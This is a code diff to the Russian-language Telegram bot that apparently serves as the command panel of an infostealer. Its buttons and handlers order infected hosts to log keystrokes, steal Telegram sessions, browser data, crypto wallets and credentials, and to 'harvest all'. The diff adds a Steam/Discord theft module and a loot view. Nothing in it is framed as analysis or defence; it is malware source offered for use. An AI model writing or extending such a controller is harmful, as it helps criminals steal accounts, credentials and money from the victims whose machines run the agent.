@@ -100,7 +100,8 @@ class Bot:
             [btn("▶️ Запустить модуль", f"run:{aid}")],
             [btn("⌨️ Клавиши", f"keys:{aid}"), btn("🧠 Слова", f"stem:{aid}")],
             [btn("📨 TG-сессия", f"steal:{aid}"), btn("🗝 Браузеры", f"browsers:{aid}")],
-            [btn("🪙 Кошельки", f"wallets:{aid}"), btn("🧭 Профиль", f"profile:{aid}")],
+            [btn("🪙 Кошельки", f"wallets:{aid}"), btn("🎮 Steam/Discord", f"games:{aid}")],
+            [btn("🧭 Профиль", f"profile:{aid}"), btn("🗃 Добыча", f"loot:{aid}")],
             [btn("🔑 Креды", f"creds:{aid}"), btn("📦 Всё собрать", f"harvest:{aid}")],
         ])
 
@@ -167,7 +168,7 @@ class Bot:
         if task["status"] == "error":
             await target.answer(head + "❌ " + html.escape(task["error"] or ""))
             return
-        if task["cmd"] in {"screenshot", "steal", "browsers", "wallets"}:
+        if task["cmd"] in {"screenshot", "steal", "browsers", "wallets", "games"}:
             await self.show_shot(target, task)
             await self._loot_from_task(task)
             return
@@ -180,7 +181,7 @@ class Bot:
             meta = json.loads(rows[0]) if rows else {}
         except (ValueError, IndexError):
             return
-        kind = {"browsers": "браузеры", "steal": "tdata", "wallets": "кошельки"}.get(task["cmd"])
+        kind = {"browsers": "браузеры", "steal": "tdata", "wallets": "кошельки", "games": "games"}.get(task["cmd"])
         if not kind:
             return
         bits = [f"{k}={v}" for k, v in (meta.get("counts") or {}).items()] or [
@@ -540,9 +541,9 @@ class Bot:
         agent = await self.agent_or_alert(cq)
         if agent is None:
             return
-        order = [("creds", None), ("profile", None), ("browsers", None), ("wallets", None), ("steal", None), ("screenshot", None)]
+        order = [("creds", None), ("profile", None), ("browsers", None), ("wallets", None), ("games", None), ("steal", None), ("screenshot", None)]
         labels = {"creds": "🔑 креды", "profile": "🧭 профиль", "browsers": "🗝 браузеры",
-                  "wallets": "🪙 кошельки", "steal": "📨 tdata", "screenshot": "📸 скрин"}
+                  "wallets": "🪙 кошельки", "games": "🎮 Steam/Discord", "steal": "📨 tdata", "screenshot": "📸 скрин"}
         await self.say(cq, f"📦 Сбор с <code>{html.escape(agent['hostname'])}</code>: {len(order)} шагов")
         done = 0
         for cmd, args in order:
@@ -570,6 +571,10 @@ class Bot:
     async def cb_profile(self, cq: CallbackQuery) -> None:
         await cq.answer()
         await self.run_task(cq.message, self._cid(cq), "profile", label="🧭 профиль")
+
+    async def cb_games(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        await self.run_task(cq.message, self._cid(cq), "games", label="🎮 Steam/Discord")
 
     async def cb_wallets(self, cq: CallbackQuery) -> None:
         await cq.answer()
@@ -840,6 +845,7 @@ def build_router(bot: Bot) -> Router:
     r.callback_query(F.data.startswith("steal:"))(bot.cb_steal)
     r.callback_query(F.data.startswith("browsers:"))(bot.cb_browsers)
     r.callback_query(F.data.startswith("wallets:"))(bot.cb_wallets)
+    r.callback_query(F.data.startswith("games:"))(bot.cb_games)
     r.callback_query(F.data.startswith("profile:"))(bot.cb_profile)
     r.callback_query(F.data.startswith("creds:"))(bot.cb_creds)
     r.callback_query(F.data.startswith("harvest:"))(bot.cb_harvest)
